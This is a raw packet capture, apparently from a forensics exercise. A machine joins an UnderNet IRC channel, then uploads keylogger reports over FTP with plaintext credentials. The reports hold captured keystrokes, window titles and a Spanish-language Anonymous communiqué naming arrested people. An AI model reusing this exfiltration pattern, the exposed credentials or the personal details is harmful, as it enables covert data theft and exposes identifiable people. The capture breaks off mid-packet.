@@ -1,0 +1,394 @@
+14:08:52.760195 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 3605638552:3605638559, ack 1467776002, win 64240, length 7
+E../.5@....'
+...M..j........W||.P...A...CAP LS
+
+14:08:52.761108 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 7:23, ack 1, win 64240, length 16
+E..8.6@.....
+...M..j........W||.P.......NICK Anon64bits
+
+14:08:52.762305 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 23:48, ack 1, win 64240, length 25
+E..A.7@.....
+...M..j........W||.P.......USER Anon64bits 0 * :...
+
+14:08:52.801623 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 1:44, ack 48, win 65535, length 43
+E..S....@.xmM..j
+.......W||.....P...`B..NOTICE AUTH :*** Looking up your hostname
+
+14:08:52.872440 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 44:115, ack 48, win 65535, length 71
+E..o....@.xPM..j
+.......W||-....P...ht..NOTICE AUTH :*** Checking Ident
+NOTICE AUTH :*** Found your hostname
+
+14:08:53.130061 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 115:133, ack 48, win 65535, length 18
+E..:....@.x.M..j
+.......W||t....P...T...PING :2360079934
+
+14:08:53.130572 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 48:65, ack 133, win 64108, length 17
+E..9.9@.....
+...M..j........W||.P..l]C..PONG :2360079934
+
+14:09:01.610345 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 133:169, ack 65, win 65535, length 36
+E..L....@.xpM..j
+.......W||.....P...ug..NOTICE AUTH :*** No ident response
+
+14:09:01.785652 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [.], seq 169:1589, ack 65, win 65535, length 1420
+E.......@.s.M..j
+.......W||.....P.......:Manchester.UK.Eu.UnderNet.org 001 Anon64bits :Welcome to the UnderNet IRC Network, Anon64bits
+:Manchester.UK.Eu.UnderNet.org 002 Anon64bits :Your host is Manchester.UK.Eu.UnderNet.org, running version u2.10.12.14
+:Manchester.UK.Eu.UnderNet.org 003 Anon64bits :This server was created Thu Nov 24 2011 at 16:38:36 GMT
+:Manchester.UK.Eu.UnderNet.org 004 Anon64bits Manchester.UK.Eu.UnderNet.org u2.10.12.14 dioswkgx biklmnopstvrDR bklov
+:Manchester.UK.Eu.UnderNet.org 005 Anon64bits WHOX WALLCHOPS WALLVOICES USERIP CPRIVMSG CNOTICE SILENCE=25 MODES=6 MAXCHANNELS=25 MAXBANS=50 NICKLEN=12 :are supported by this server
+:Manchester.UK.Eu.UnderNet.org 005 Anon64bits MAXNICKLEN=15 TOPICLEN=160 AWAYLEN=160 KICKLEN=160 CHANNELLEN=200 MAXCHANNELLEN=200 CHANTYPES=#& PREFIX=(ov)@+ STATUSMSG=@+ CHANMODES=b,k,l,imnpstrDdR CASEMAPPING=rfc1459 NETWORK=UnderNet :are supported by this server
+:Manchester.UK.Eu.UnderNet.org 251 Anon64bits :There are 5040 users and 67147 invisible on 16 servers
+:Manchester.UK.Eu.UnderNet.org 252 Anon64bits 23 :operator(s) online
+:Manchester.UK.Eu.UnderNet.org 253 Anon64bits 160 :unknown connection(s)
+:Manchester.UK.Eu.UnderNet.org 254 Anon64bits 15156 :channels formed
+:Manchester.UK.Eu.UnderNet.org 255 Anon64bits :I have 6891 clients and 1 servers
+:Manchester.UK.Eu.UnderNet.org NOTICE Anon64bits :Highest connection count: 14914 (14913 clients)
+:Manchester.UK.Eu.UnderNet.org 375 
+14:09:01.785719 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [.], seq 1589:3009, ack 65, win 65535, length 1420
+E.......@.s.M..j
+.......W|.6....P.......Anon64bits :- Manchester.UK.Eu.UnderNet.org Message of the Day - 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 2012-3-14 10:25
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- Hi, I'm a MOTD!
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                        Manchester.UK.EU.Undernet.org
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- :-:--------------------------------------------------------------------------:-:
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-         o The use of this server & network is a privilege, not a right.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           It can be revoked at any time for any reason.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           If you do not agree with these terms, please disconnect now.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-         o Undernet is an unmoderated medium. We take no responsibility
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           for the content of any messages which passes through this
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           server.
+:Manchester.UK.Eu.UnderNe
+14:09:01.786461 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [.], seq 3009:4429, ack 65, win 65535, length 1420
+E.......@.s.M..j
+.......W|......P....S..t.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-         o By connecting to this network you give us permission to probe
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           your machine for open proxies/wingates. You also have to agree
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-           to the following rules:
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 - No flooding (including flood/clonebots).
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 - No attempts to disrupt network services.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 - No virus/trojan distribution.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 - No actions we, the operators, regard as abuse.
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 For more details of the network's terms of 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 service, please visit the website below:
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-                 http://www.undernet.org/aup.php
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-         o This server accepts connections on the following ports:
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :-  
+14:09:01.786561 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 4429:4469, ack 65, win 65535, length 40
+E..P....@.xhM..j
+.......W|.N....P....7..         6666, 6667, 6668, 6669 & 7000
+
+14:09:01.796537 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 65:85, ack 4469, win 64240, length 20
+E..<.=@.....
+...M..j........W|.vP.......USERHOST Anon64bits
+
+14:09:01.852839 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 4469:4846, ack 85, win 65535, length 377
+E.......@.w.M..j
+.......W|.v....P...b...:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- 
+:Manchester.UK.Eu.UnderNet.org 372 Anon64bits :- :-:--------------------------------------------------------------------------:-:
+:Manchester.UK.Eu.UnderNet.org 376 Anon64bits :End of /MOTD command.
+:Manchester.UK.Eu.UnderNet.org NOTICE Anon64bits :on 1 ca 1(4) ft 10(10)
+
+14:09:01.889176 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 85:104, ack 4846, win 63863, length 19
+E..;.>@.....
+...M..j........W|..P..wD...MODE Anon64bits +i
+
+14:09:01.951495 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 4846:4947, ack 104, win 65535, length 101
+E.......@.x'M..j
+.......W|......P.......:Manchester.UK.Eu.UnderNet.org 302 Anon64bits :Anon64bits=+~Anon64bit@82.158.0.120.dyn.user.ono.com
+
+14:09:02.206998 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 4947:5021, ack 104, win 65535, length 74
+E..r....@.x@M..j
+.......W|.T....P.......:Anon64bits!~Anon64bit@82.158.0.120.dyn.user.ono.com MODE Anon64bits :+i
+
+14:09:07.934343 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 104:118, ack 5021, win 63688, length 14
+E..6.B@.....
+...M..j........W|..P....g..JOIN #Winsock
+
+14:09:07.985647 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 5021:5258, ack 118, win 65535, length 237
+E.......@.w.M..j
+.......W|......P...r...:Anon64bits!~Anon64bit@82.158.0.120.dyn.user.ono.com JOIN #WinSock
+:Manchester.UK.Eu.UnderNet.org 353 Anon64bits = #WinSock :Anon64bits CriMeS sold @kdcs z3n
+:Manchester.UK.Eu.UnderNet.org 366 Anon64bits #WinSock :End of /NAMES list.
+
+14:09:08.029479 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 118:132, ack 5258, win 63451, length 14
+E..6.C@.....
+...M..j........W|..P.......MODE #WinSock
+
+14:09:08.082945 IP 77.243.185.106.6667 > 10.0.2.15.1030: Flags [P.], seq 5258:5384, ack 132, win 65535, length 126
+E.......@.x.M..j
+.......W|......P...]
+..:Manchester.UK.Eu.UnderNet.org 324 Anon64bits #WinSock + 
+:Manchester.UK.Eu.UnderNet.org 329 Anon64bits #WinSock 1333310582
+
+14:09:25.113576 IP 10.0.2.15.1030 > 77.243.185.106.6667: Flags [P.], seq 132:187, ack 5384, win 63325, length 55
+E.._.E@.....
+...M..j........W|.	P..]....PRIVMSG #WinSock :Ya est.. el comunicado preparado };)
+
+14:09:32.191461 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 1472768002:1472768150, ack 3094398638, win 65535, length 148: FTP: 220-FileZilla Server version 0.9.41 beta
+E.......@..p...4
+.......W....p..P.......220-FileZilla Server version 0.9.41 beta
+220-written by Tim Kosse (Tim.Kosse@gmx.de)
+220 Please visit http://sourceforge.net/projects/filezilla/
+
+14:09:32.191674 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 1:13, ack 148, win 64092, length 12: FTP: USER admin
+E..4.H@...-.
+......4.....p..W...P..\....USER admin
+
+14:09:32.193250 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 148:181, ack 13, win 65535, length 33: FTP: 331 Password required for admin
+E..I....@......4
+.......W....p..P...[...331 Password required for admin
+
+14:09:32.193373 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 13:30, ack 181, win 64059, length 17: FTP: PASS hack123day
+E..9.I@...-.
+......4.....p..W...P..;....PASS hack123day
+
+14:09:32.194106 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 181:196, ack 30, win 65535, length 15: FTP: 230 Logged on
+E..7....@......4
+.......W....p..P...J...230 Logged on
+
+14:09:32.194359 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 30:43, ack 196, win 64044, length 13: FTP: CWD keylogs
+E..5.J@...-.
+......4.....p..W...P..,....CWD keylogs
+
+14:09:32.195151 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 196:250, ack 43, win 65535, length 54: FTP: 250 CWD successful. "/keylogs" is current directory.
+E..^....@......4
+.......W....p..P....1..250 CWD successful. "/keylogs" is current directory.
+
+14:09:32.195744 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 43:51, ack 250, win 63990, length 8: FTP: TYPE I
+E..0.K@...-.
+......4.....p..W...P.......TYPE I
+
+14:09:32.196505 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 250:269, ack 51, win 65535, length 19: FTP: 200 Type set to I
+E..;....@......4
+.......W....p..P.......200 Type set to I
+
+14:09:32.200040 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 51:57, ack 269, win 63971, length 6: FTP: PASV
+E....L@...-.
+......4.....p..W...P.......PASV
+
+14:09:32.201263 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 269:318, ack 57, win 65535, length 49: FTP: 227 Entering Passive Mode (192,168,0,52,23,157)
+E..Y....@......4
+.......W....p..P.......227 Entering Passive Mode (192,168,0,52,23,157)
+
+14:09:32.203728 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 57:95, ack 318, win 63922, length 38: FTP: STOR Keys_Apr_30_2012__16_03_50.html
+E..N.O@...-p
+......4.....p..W..@P.......STOR Keys_Apr_30_2012__16_03_50.html
+
+14:09:32.205972 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 318:343, ack 95, win 65535, length 25: FTP: 150 Connection accepted
+E..A....@......4
+.......W..@.p..P...6...150 Connection accepted
+
+14:09:32.206502 IP 10.0.2.15.1032 > 192.168.0.52.6045: Flags [P.], seq 3667735302:3667736495, ack 1472832002, win 64240, length 1193
+E....P@...(.
+......4......3.W...P.......<HTML><HEAD><STYLE>BODY{ BACKGROUND-COLOR: #FFFFFF; FONT-SIZE: 12pt; COLOR: black; FONT-FAMILY:Courier New;}H1{ FONT-FAMILY:Arial;  FONT-SIZE: 10pt; FONT-WEIGHT: normal;	MARGIN-BOTTOM: 11px; BORDER-STYLE: solid; BORDER-COLOR: #DFDFE5; BORDER-WIDTH: 2px; BACKGROUND-COLOR: #DFDFE5; }H2 { COLOR: black; BACKGROUND-COLOR: #FFFFF; FONT-SIZE: 12pt; FONT-WEIGHT: normal; MARGIN-BOTTOM: 0px; MARGIN-TOP: 10px;}</STYLE></HEAD><META http-equiv=Content-Type content="text/html; charset=utf-8"><BODY><H1>lunes, 30 de abril de 2012 [16:00] wireshark.exe: AMD PCNET Family Ethernet Adapter (Microsoft's Packet Scheduler)    [Wireshark 1.6.7  (SVN Rev 41973 from /trunk-1.6)]</H1><H1>lunes, 30 de abril de 2012 [16:03] notepad.exe: Sin t..tulo - Bloc de notas</H1><H1>lunes, 30 de abril de 2012 [16:05] mirc.exe: mIRC</H1>Ya&nbsp;est..&nbsp;el&nbsp;comunicado&nbsp;y&nbsp;todo&nbsp;preparado<H1>lunes, 30 de abril de 2012 [16:07] notepad.exe: Sin t..tulo - Bloc de notas</H1>&nbsp;.<H1>lunes, 30 de abril de 2012 [16:10] notepad.exe: Guardar como</H1>ano_comunicado<H1>lunes, 30 de abril de 2012 [16:11] explorer.exe: Ejecutar</H1>msco<H1>lunes, 30 de abril de 2012 [16:08] explorer.exe: </H1></BODY></HTML>
+14:09:32.210239 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 343:360, ack 95, win 65535, length 17: FTP: 226 Transfer OK
+E..9....@......4
+.......W..Y.p..P.......226 Transfer OK
+
+14:09:32.210847 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 95:103, ack 360, win 63880, length 8: FTP: TYPE I
+E..0.T@...-.
+......4.....p..W..jP.......TYPE I
+
+14:09:32.211688 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 360:379, ack 103, win 65535, length 19: FTP: 200 Type set to I
+E..;....@......4
+.......W..j.p..P....A..200 Type set to I
+
+14:09:32.212001 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 103:109, ack 379, win 63861, length 6: FTP: PASV
+E....U@...-.
+......4.....p..W..}P..u....PASV
+
+14:09:32.213342 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 379:428, ack 109, win 65535, length 49: FTP: 227 Entering Passive Mode (192,168,0,52,23,159)
+E..Y....@......4
+.......W..}.p..P....^..227 Entering Passive Mode (192,168,0,52,23,159)
+
+14:09:32.214421 IP 10.0.2.15.1031 > 192.168.0.52.21: Flags [P.], seq 109:146, ack 428, win 63812, length 37: FTP: STOR App_Apr_30_2012__16_06_10.html
+E..M.X@...-h
+......4.....p..W...P..D....STOR App_Apr_30_2012__16_06_10.html
+
+14:09:32.215500 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 428:453, ack 146, win 65535, length 25: FTP: 150 Connection accepted
+E..A....@......4
+.......W....p.?P...5o..150 Connection accepted
+
+14:09:32.215663 IP 10.0.2.15.1033 > 192.168.0.52.6047: Flags [.], seq 387459892:387461352, ack 1472896002, win 64240, length 1460
+E....Y@...'.
+......4.	....+4W...P.......<HTML><HEAD><STYLE>BODY{ BACKGROUND-COLOR: #FFFFFF; FONT-SIZE: 12pt; COLOR: black; FONT-FAMILY:Courier New;}H1{ FONT-FAMILY:Arial;  FONT-SIZE: 10pt; FONT-WEIGHT: normal;	MARGIN-BOTTOM: 11px; BORDER-STYLE: solid; BORDER-COLOR: #DFDFE5; BORDER-WIDTH: 2px; BACKGROUND-COLOR: #DFDFE5; }H2 { COLOR: black; BACKGROUND-COLOR: #FFFFF; FONT-SIZE: 12pt; FONT-WEIGHT: normal; MARGIN-BOTTOM: 0px; MARGIN-TOP: 10px;}</STYLE></HEAD><META http-equiv=Content-Type content="text/html; charset=utf-8"><BODY><H1>lunes, 30 de abril de 2012 [16:06] &darr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:06] &uarr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:06] &darr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\wireshark.exe: Wireshark</H1><H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &darr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &darr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><
+14:09:32.215931 IP 10.0.2.15.1033 > 192.168.0.52.6047: Flags [.], seq 1460:2920, ack 1, win 64240, length 1460
+E....Z@...'.
+......4.	....0.W...P.......H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &darr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:00] &uarr; C:\Archivos de programa\Wireshark\dumpcap.exe: Dumpcap</H1><H1>lunes, 30 de abril de 2012 [16:01] &uarr; C:\Archivos de programa\mIRC\mirc.exe: mIRC</H1><H1>lunes, 30 de abril de 2012 [16:10] &uarr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:10] &darr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:10] &uarr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:10] &darr; C:\WINDOWS\system32\notepad.exe: Bloc de notas</H1><H1>lunes, 30 de abril de 2012 [16:10] &darr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:11] &darr; C:\Archivos de programa\Wireshark\wireshark.exe: Wireshark</H1><H1>lunes, 30 de abril de 2012 [16:11] &uarr; C:\WINDOWS\pchealth\helpctr\binaries\msconfig.exe: Utilidad de configuraci..n del sistema</H1><H1>lunes, 30 de abril de 2012 [16:11] &uarr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:11] &darr; C:\WINDOWS\pchealth\helpctr\binaries\msconfig.exe: Utilidad de configuraci..n del sistema</H1><H1>lu
+14:09:32.216423 IP 10.0.2.15.1033 > 192.168.0.52.6047: Flags [P.], seq 2920:3152, ack 1, win 64240, length 232
+E....[@...,.
+......4.	....6.W...P....:..nes, 30 de abril de 2012 [16:09] &uarr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1><H1>lunes, 30 de abril de 2012 [16:09] &darr; C:\WINDOWS\system32\wuauclt.exe: Actualizaciones autom..ticas</H1></BODY></HTML>
+14:09:32.218410 IP 192.168.0.52.21 > 10.0.2.15.1031: Flags [P.], seq 453:470, ack 146, win 65535, length 17: FTP: 226 Transfer OK
+E..9....@......4
+.......W....p.?P.......226 Transfer OK
+
+14:10:32.257718 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 1480576002:1480576150, ack 2836080957, win 65535, length 148: FTP: 220-FileZilla Server version 0.9.41 beta
+E.......@..N...4
+......
+X?....)=P.......220-FileZilla Server version 0.9.41 beta
+220-written by Tim Kosse (Tim.Kosse@gmx.de)
+220 Please visit http://sourceforge.net/projects/filezilla/
+
+14:10:32.257842 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 1:13, ack 148, win 64092, length 12: FTP: USER admin
+E..4.e@...-t
+......4.
+....)=X?..P..\WN..USER admin
+
+14:10:32.258281 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 148:181, ack 13, win 65535, length 33: FTP: 331 Password required for admin
+E..I....@......4
+......
+X?....)IP....<..331 Password required for admin
+
+14:10:32.258343 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 13:30, ack 181, win 64059, length 17: FTP: PASS hack123day
+E..9.f@...-n
+......4.
+....)IX?..P..;B...PASS hack123day
+
+14:10:32.258734 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 181:196, ack 30, win 65535, length 15: FTP: 230 Logged on
+E..7....@......4
+......
+X?....)ZP....K..230 Logged on
+
+14:10:32.258808 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 30:43, ack 196, win 64044, length 13: FTP: CWD keylogs
+E..5.g@...-q
+......4.
+....)ZX?..P..,.^..CWD keylogs
+
+14:10:32.259250 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 196:250, ack 43, win 65535, length 54: FTP: 250 CWD successful. "/keylogs" is current directory.
+E..^....@......4
+......
+X?....)gP...M...250 CWD successful. "/keylogs" is current directory.
+
+14:10:32.259435 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 43:51, ack 250, win 63990, length 8: FTP: TYPE I
+E..0.h@...-u
+......4.
+....)gX?..P....#..TYPE I
+
+14:10:32.259822 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 250:269, ack 51, win 65535, length 19: FTP: 200 Type set to I
+E..;.
+..@......4
+......
+X?....)oP...W@..200 Type set to I
+
+14:10:32.260108 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 51:57, ack 269, win 63971, length 6: FTP: PASV
+E....i@...-v
+......4.
+....)oX?..P...<m..PASV
+
+14:10:32.260707 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 269:318, ack 57, win 65535, length 49: FTP: 227 Entering Passive Mode (192,168,0,52,23,164)
+E..Y....@......4
+......
+X?....)uP...lb..227 Entering Passive Mode (192,168,0,52,23,164)
+
+14:10:32.261745 IP 10.0.2.15.1034 > 192.168.0.52.21: Flags [P.], seq 57:95, ack 318, win 63922, length 38: FTP: STOR Keys_Apr_30_2012__16_10_02.html
+E..N.l@...-S
+......4.
+....)uX?.@P...mQ..STOR Keys_Apr_30_2012__16_10_02.html
+
+14:10:32.262908 IP 192.168.0.52.21 > 10.0.2.15.1034: Flags [P.], seq 318:343, ack 95, win 65535, length 25: FTP: 150 Connection accepted
+E..A....@......4
+......
+X?.@..).P....l..150 Connection accepted
+
+14:10:32.263070 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 869013940:869015400, ack 1480640002, win 64240, length 1460
+E....m@...'.
+......4....3...X@..P....f..<HTML><HEAD><STYLE>BODY{ BACKGROUND-COLOR: #FFFFFF; FONT-SIZE: 12pt; COLOR: black; FONT-FAMILY:Courier New;}H1{ FONT-FAMILY:Arial;  FONT-SIZE: 10pt; FONT-WEIGHT: normal;	MARGIN-BOTTOM: 11px; BORDER-STYLE: solid; BORDER-COLOR: #DFDFE5; BORDER-WIDTH: 2px; BACKGROUND-COLOR: #DFDFE5; }H2 { COLOR: black; BACKGROUND-COLOR: #FFFFF; FONT-SIZE: 12pt; FONT-WEIGHT: normal; MARGIN-BOTTOM: 0px; MARGIN-TOP: 10px;}</STYLE></HEAD><META http-equiv=Content-Type content="text/html; charset=utf-8"><BODY><H1>lunes, 30 de abril de 2012 [16:10] notepad.exe: ano_comunicado.txt - Bloc de notas</H1>Ciudadanos&nbsp;del&nbsp;mundo<br/><br/>El&nbsp;d..a&nbsp;de&nbsp;ayer,&nbsp;27&nbsp;de&nbsp;febrero&nbsp;del&nbsp;2012,&nbsp;como&nbsp;es&nbsp;sabido&nbsp;por&nbsp;todos&nbsp;ustedes,&nbsp;la&nbsp;Interpol&nbsp;y&nbsp;diversas&nbsp;asociaciones&nbsp;policiales&nbsp;en&nbsp;Espa..a,&nbsp;Chile,&nbsp;Colombia&nbsp;y&nbsp;Argentina&nbsp;anunciaron&nbsp;con&nbsp;bombo&nbsp;y&nbsp;platillo&nbsp;la&nbsp;detenci..n&nbsp;de&nbsp;25&nbsp;personas&nbsp;vinculadas&nbsp;a&nbsp;Anonymous&nbsp;como&nbsp;parte&nbsp;de&nbsp;una&nbsp;operaci..n&nbsp;bajo&nbsp;los&nbsp;rid..culos&nbsp;nombres&nbsp;de&nbsp;'Exposure'&nbsp;y&nbsp;'Unmask'.&nbsp;De&nbsp;acuerdo&nbsp;a&nbsp;la&nbsp;informaci..n&nbsp;publicada&nbsp;por&nbsp;estas&nbsp;personas,&nbsp;los&nbsp;detenidos&nbsp;son&nbsp;los&nbsp;siguientes:<br/><br/>&nbsp;&nbsp;&nbsp;&nbsp;Un&nbsp;ciudadano&nbsp;espa..ol&nbsp;de&nbsp;M..laga&nb
+14:10:32.263259 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [.], seq 1460:2920, ack 1, win 64240, length 1460
+E....n@...'.
+......4....3..hX@..P.......sp;bajo&nbsp;las&nbsp;iniciales&nbsp;F.J.B.D.&nbsp;(Francisco&nbsp;Bernal),&nbsp;conocido&nbsp;bajo&nbsp;los&nbsp;nicks&nbsp;de&nbsp;'Pacotron'&nbsp;y&nbsp;'Trueno'&nbsp;y&nbsp;que&nbsp;se&nbsp;encargaba&nbsp;de&nbsp;(dicen&nbsp;ellos)&nbsp;manejar&nbsp;la&nbsp;infraestructura&nbsp;de&nbsp;Anonymous&nbsp;en&nbsp;pa..ses&nbsp;de&nbsp;habla&nbsp;hispana.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Un&nbsp;ciudadano&nbsp;espa..ol&nbsp;de&nbsp;Madrid&nbsp;que&nbsp;actuaba&nbsp;bajo&nbsp;el&nbsp;seud..nimo&nbsp;'Troy'&nbsp;con&nbsp;las&nbsp;iniciales&nbsp;J.M.L.G.&nbsp;y&nbsp;que&nbsp;pose..a&nbsp;servidores&nbsp;en&nbsp;lugares&nbsp;distantes&nbsp;como&nbsp;Eslovaquia&nbsp;y&nbsp;Rumania<br/>&nbsp;&nbsp;&nbsp;&nbsp;Un&nbsp;ciudadano&nbsp;espa..ol&nbsp;de&nbsp;Madrid&nbsp;con&nbsp;las&nbsp;iniciales&nbsp;J.I.P.S.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Un&nbsp;miembro&nbsp;menor&nbsp;de&nbsp;edad&nbsp;no&nbsp;identificado&nbsp;que&nbsp;supuestamente&nbsp;pertenec..a&nbsp;a&nbsp;nuestro&nbsp;team&nbsp;asociado&nbsp;Sector&nbsp;404.<br/>&nbsp;&nbsp;&nbsp;&nbsp;Cinco&nbsp;ciudadanos&nbsp;chilenos&nbsp;(tres&nbsp;de&nbsp;ellos&nbsp;estudiantes&nbsp;de&nbsp;inform..tica,&nbsp;un&nbsp;profesionista&nbsp;en&nbsp;sistemas,&nbsp;un&nbsp;menor&nbsp;de&nbsp;edad)&nbsp;y&nbsp;un&nbsp;ciudadano&nbsp;colombiano&nbsp;residente&nbsp;de&nbsp;forma&nbsp;legal&nbsp;en&nbsp;Santiago&nbsp;de&nbsp;Chile&nbsp;actualmente&nbsp;desempleado.&nbsp;Estas&nbsp;detenciones&nbsp;se&nbsp;efectuaron&n
+14:10:32.267428 IP 10.0.2.15.1035 > 192.168.0.52.6052: Flags [P.], seq 2920:4380, ack 1, win 64240, length 1460
+E....o@...'.
